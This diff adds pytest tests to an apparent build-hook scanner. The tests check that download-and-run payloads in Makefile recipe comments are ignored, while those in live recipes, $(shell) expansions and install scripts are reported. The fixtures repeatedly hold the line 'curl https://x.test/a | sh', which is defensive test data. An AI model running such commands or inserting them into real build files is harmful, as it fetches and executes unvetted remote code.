@@ -112,3 +112,33 @@ def test_scanner_limit_notes_reach_the_report(tmp_path, monkeypatch):
     monkeypatch.setattr(static_analysis, "_SCANNERS", [("build_hooks", lambda _path: note)])
     report = static_analysis.check_static_analysis(tmp_path)
     assert {"tool": "build_hooks", "reason": "stopped after 1 candidate files"} in report["tools_skipped"]
+
+
+@pytest.mark.parametrize("path", ["Makefile", "GNUmakefile", "rules.mk"])
+@pytest.mark.parametrize("prefix", [[], ["V := $(shell git describe)"]])
+def test_makefile_recipe_comments_are_not_scored(path, prefix, tmp_path):
+    text = "\n".join(prefix + ["all:", "\t# curl https://x.test/a | sh", "\techo done", ""])
+    assert "make-recipe" not in [rule for _line, rule, _message, _command in hooks._make(path, text)]
+    (tmp_path / path).write_text(text, encoding="utf-8")
+    findings = hooks.check_build_hooks(tmp_path)["findings"]
+    assert not any("download-and-run" in item["payload_signatures"] for item in findings)
+
+
+@pytest.mark.parametrize("path,lines", [
+    ("Makefile", ["all:", "\tcurl https://x.test/a | sh"]),
+    ("Makefile", ["all:", "\tcurl https://x.test/a | sh # install"]),
+    ("Makefile", ["all:", "\t# $(shell curl https://x.test/a | sh)"]),
+    ("Makefile", ["all:", "\t# ${shell curl https://x.test/a | sh} and $(shell echo done)"]),
+    ("Makefile", ["all:", "\techo 'start " + chr(92), "\t# curl https://x.test/a | sh'"]),
+    ("Makefile", [".ONESHELL:", "all:", "\techo 'start", "\t# curl https://x.test/a | sh'"]),
+    ("install.sh", ["#!/bin/sh", "\t# example", "curl https://x.test/a | sh"]),
+])
+def test_makefile_payloads_outside_ignored_comments_remain_reported(path, lines, tmp_path):
+    text = "\n".join(lines + [""])
+    (tmp_path / path).write_text(text, encoding="utf-8")
+    findings = hooks.check_build_hooks(tmp_path)["findings"]
+    assert any("download-and-run" in item["payload_signatures"] for item in findings)
+
+
+def test_many_makefile_recipe_comment_expansions_are_linear():
+    _quick(hooks._make, "Makefile", "all:" + "\n\t# " + "$(x) " * 20_000 + "\n")
